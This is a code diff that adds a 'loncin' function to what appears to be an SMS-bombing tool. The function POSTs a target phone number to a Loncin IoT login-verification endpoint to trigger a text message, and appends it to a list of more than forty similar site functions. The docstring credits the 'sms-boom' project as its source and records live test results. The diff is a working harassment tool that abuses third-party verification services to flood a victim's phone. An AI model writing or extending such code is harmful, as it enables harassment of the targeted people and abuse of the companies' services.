@@ -2857,4 +2857,54 @@ def daojia(tab, browser, phone, dry_run=True):
     return None
 
 
-FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo, hujiang, cctalk, neteasecg, juhe, tanwan, qzrc, muchong, jiemo, danke, jiuwei, ixingoo, hypergryph, jihuanshe, hulian120, yinghecloud, hosian, iskytrip, starrypro, gdccdz, ycfwcx, maogp, gaodun, jinnuodai, touker, guominpension, daoran, cdrtc, sxweiyong, vqiot, gzjingzhen, daojia]
+def loncin(tab, browser, phone, dry_run=True):
+    """210 隆鑫（iot-api.loncinindustries.com）——来自 GitHub joyear08/sms-boom 的 sms.py 捕获重放
+    （send_087，此前双测通过但未用的余量；site17 未占用）。
+
+    2026-12-25 实测（随机号 + 非法号 12345 双测）：
+      POST https://iot-api.loncinindustries.com/api/login/login-monile-verify
+           body = 手机号（纯字符串）
+        -> {"success":true,"message":"操作成功！","code":200}      # 成功
+        非法号 12345 -> {"success":false,"message":"手机号格式错误","code":500}
+
+    成功判定：success is True 或 code == 200。
+    """
+    try:
+        import requests
+    except Exception as e:
+        logger.info(f'loncin失败：缺少 requests（{e}）')
+        return None
+
+    s = requests.Session()
+    s.trust_env = False
+    s.proxies = {}
+    s.headers.update({'Content-Language': 'zh_CN', 'Platform': 'ANDROID', 'Mansuoid': '', 'Blade-Auth': '', 'Version': '1.3.1', 'PhoneModel': 'vivo_iPA2375', 'Source': 'VOGE', 'Content-Type': 'application/json; charset=utf-8', 'User-Agent': 'okhttp/4.9.3'})
+
+    if dry_run:
+        try:
+            r = s.get('https://iot-api.loncinindustries.com/', timeout=10)
+            logger.info(f'loncin dry-run 通过（站点连通 HTTP {r.status_code}）')
+        except Exception as e:
+            logger.info(f'loncin dry-run：连通性检查异常 {e}')
+        return None
+
+    try:
+        r = s.post('https://iot-api.loncinindustries.com/api/login/login-monile-verify',
+                   data=phone, timeout=15)
+        body = r.text
+    except Exception as e:
+        logger.info(f'loncin失败：请求异常 {e}')
+        return None
+
+    logger.info(f'----loncin{mask_phone(phone)}----：{body[:200]}')
+    try:
+        j = r.json()
+    except Exception:
+        return None
+    if j.get('success') is True or j.get('code') == 200:
+        return body
+    logger.info(f'loncin失败：{j.get("message") or j.get("code")}')
+    return None
+
+
+FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo, hujiang, cctalk, neteasecg, juhe, tanwan, qzrc, muchong, jiemo, danke, jiuwei, ixingoo, hypergryph, jihuanshe, hulian120, yinghecloud, hosian, iskytrip, starrypro, gdccdz, ycfwcx, maogp, gaodun, jinnuodai, touker, guominpension, daoran, cdrtc, sxweiyong, vqiot, gzjingzhen, daojia, loncin]
